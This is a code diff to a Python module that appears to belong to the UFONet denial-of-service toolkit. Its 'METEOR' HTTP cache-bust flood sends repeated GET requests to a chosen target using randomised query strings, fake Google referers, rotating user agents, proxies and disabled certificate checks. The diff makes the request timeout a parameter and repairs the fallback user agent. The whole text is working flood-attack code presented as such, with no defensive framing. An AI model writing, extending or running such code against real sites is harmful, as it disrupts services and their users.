@@ -28,7 +28,7 @@ except ImportError:
 def _rand(n):
     return ''.join(random.choice(string.ascii_letters + string.digits) for _ in range(n))
 
-def meteorize(self, target, rounds, proxy):
+def meteorize(self, target, rounds, proxy, timeout):
     n=0
     proxyD = {"http": proxy, "https": proxy}
     try:
@@ -50,7 +50,7 @@ def meteorize(self, target, rounds, proxy):
                 'Referer': 'https://www.google.com/?q=' + _rand(8),
             }
             try:
-                requests.get(target, params=params, headers=headers, proxies=proxyD, verify=False, timeout=8)
+                requests.get(target, params=params, headers=headers, proxies=proxyD, verify=False, timeout=timeout)
                 print("[Info] [AI] [METEOR] Strike ["+str(n)+"] -> [HIT!]")
             except Exception:
                 print("[Error] [AI] [METEOR] Failed strike ["+str(n)+"]")
@@ -66,9 +66,11 @@ class GOLDENEYE(object):
                 for a in f.readlines():
                     self.agents.append(a)
         except Exception:
+            pass
+        if not self.agents:
             self.agents = ['Mozilla/5.0 (UFONet-METEOR)']
         self.user_agent = self.agents[0]
 
-    def attacking(self, target, rounds, proxy=None):
+    def attacking(self, target, rounds, proxy=None, timeout=5):
         print("[Info] [AI] HTTP cache-bust flood (METEOR) is ready to fire: [", rounds, "strikes ]")
-        meteorize(self, target, rounds, proxy)
+        meteorize(self, target, rounds, proxy, timeout)
